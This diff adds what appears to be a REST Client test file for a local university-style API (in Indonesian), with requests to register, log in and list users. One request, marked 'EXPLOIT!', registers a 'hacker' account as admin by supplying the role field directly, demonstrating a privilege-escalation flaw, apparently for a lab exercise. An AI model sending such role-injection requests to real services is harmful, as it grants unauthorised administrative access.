@@ -1,0 +1,48 @@
+### Test API Endpoints
+### Gunakan VSCode REST Client extension atau cURL
+
+### 1. Register sebagai Mahasiswa (Normal)
+POST http://localhost:5000/api/register
+Content-Type: application/json
+
+{
+  "username": "student1",
+  "password": "pass123",
+  "role": "mahasiswa"
+}
+
+###
+
+### 2. Register sebagai Admin (EXPLOIT!)
+POST http://localhost:5000/api/register
+Content-Type: application/json
+
+{
+  "username": "hacker",
+  "password": "admin123",
+  "role": "admin"
+}
+
+###
+
+### 3. Login
+POST http://localhost:5000/api/login
+Content-Type: application/json
+
+{
+  "username": "hacker",
+  "password": "admin123"
+}
+
+###
+
+### 4. Get All Users
+GET http://localhost:5000/api/users
+
+###
+
+### 5. Get User by ID
+GET http://localhost:5000/api/user/1
+
+###
+
